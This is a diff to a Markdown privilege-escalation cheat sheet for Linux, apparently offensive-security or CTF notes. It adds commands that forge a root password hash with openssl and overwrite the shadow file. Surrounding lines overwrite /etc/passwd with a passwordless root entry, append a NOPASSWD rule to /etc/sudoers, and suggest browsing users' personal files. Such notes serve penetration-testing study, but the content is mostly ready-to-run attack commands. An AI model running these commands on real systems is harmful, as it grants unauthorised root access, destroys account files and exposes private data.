@@ -460,12 +460,18 @@ Try different default passswords such as the username itself , password , root ,
 if user can write into these files , just add root user and password by:   
 `echo root::0:0:root:/root:/bin/bash > /etc/passwd`    
 
+`ls -lah /etc/shadow`    
+create password:        
+`openssl passwd -1 -salt xyz  yourpass`    
+`echo 'root:$1$xyz$X5pC0RUqKE5mOgXcDDgFk0:17774:0:99999:7:::' > shadow`    
 
 `ls -lah /etc/sudoers`    
 
 if user can write into this file, just add user to sudoer list    
 `username ALL=(ALL) ALL`    
 `echo "currentusername ALL=NOPASSWD:ALL" >> /etc/sudoers`    
+
+
 
 **Home Directory**
 Go to users home directory and read in their Desktop/Documents if theres any interesting files    
